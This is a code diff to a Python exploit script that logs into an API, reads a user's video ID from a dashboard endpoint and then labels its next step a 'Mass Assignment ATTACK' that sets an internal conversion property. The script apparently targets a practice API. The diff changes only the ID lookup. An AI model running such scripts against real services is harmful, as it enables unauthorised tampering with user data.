@@ -35,18 +35,17 @@ def login(base_url: str, email: str, password: str, timeout: float = 15) -> Opti
         return None
 
 
-def get_user_videos(base_url: str, token: str, timeout: float = 15) -> List[Dict[str, Any]]:
-    """Get user's videos"""
-    url = f"{base_url.rstrip('/')}/identity/api/v2/user/videos"
+def get_dashboard(base_url: str, token: str, timeout: float = 15) -> Optional[Dict[str, Any]]:
+    """Get the user dashboard (includes the user's profile video_id)."""
+    url = f"{base_url.rstrip('/')}/identity/api/v2/user/dashboard"
     headers = {"Authorization": f"Bearer {token}"}
     try:
         r = requests.get(url, headers=headers, timeout=timeout)
         r.raise_for_status()
-        data = r.json()
-        return data.get("videos") or []
+        return r.json()
     except requests.RequestException as e:
-        print(f"[!] get_user_videos failed: {e}")
-        return []
+        print(f"[!] get_dashboard failed: {e}")
+        return None
 
 
 def update_video_property(base_url: str, token: str, video_id: str, conversion_params: str, timeout: float = 15) -> Optional[Dict[str, Any]]:
@@ -92,14 +91,13 @@ def main():
         sys.exit(1)
     print("[+] Logged in")
 
-    print(f"\n[2] Getting user videos...")
-    videos = get_user_videos(base_url, token)
-    if not videos:
+    print(f"\n[2] Getting user video ID...")
+    dashboard = get_dashboard(base_url, token)
+    if not dashboard or dashboard.get("video_id") is None:
         print("[!] No videos found")
         sys.exit(1)
 
-    video = videos[0]
-    video_id = video.get("id")
+    video_id = dashboard.get("video_id")
     print(f"[+] Using video ID: {video_id}")
 
     print(f"\n[3] Mass Assignment ATTACK: Updating video with internal property...")
